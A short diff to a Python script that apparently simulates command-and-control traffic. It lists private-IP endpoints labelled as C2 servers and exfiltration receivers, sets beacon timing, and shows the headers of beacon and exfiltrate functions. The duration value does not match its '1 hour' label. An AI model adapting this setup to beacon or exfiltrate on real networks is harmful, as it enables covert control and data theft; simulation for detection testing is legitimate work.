@@ -23,6 +23,7 @@ C2_ENDPOINTS = [
     {"ip": "192.168.1.156", "port": 9999,  "role": "exfil_receiver"},
     {"ip": "192.168.1.170", "port": 5555,  "role": "secondary_c2"},
 ]
+# change to your own endpoints
 
 DURATION         = 3600000   # 1 hour
 BEACON_INTERVAL  = 10      # seconds between beacons per endpoint
@@ -79,7 +80,7 @@ def beacon(endpoint):
 
 
 def exfiltrate(endpoint):
-    """Send bursts of exfiltrated data to receiver endpoint."""
+    # Send bursts of exfiltrated data to receiver endpoint.
     ip   = endpoint["ip"]
     port = endpoint["port"]
     role = endpoint["role"]
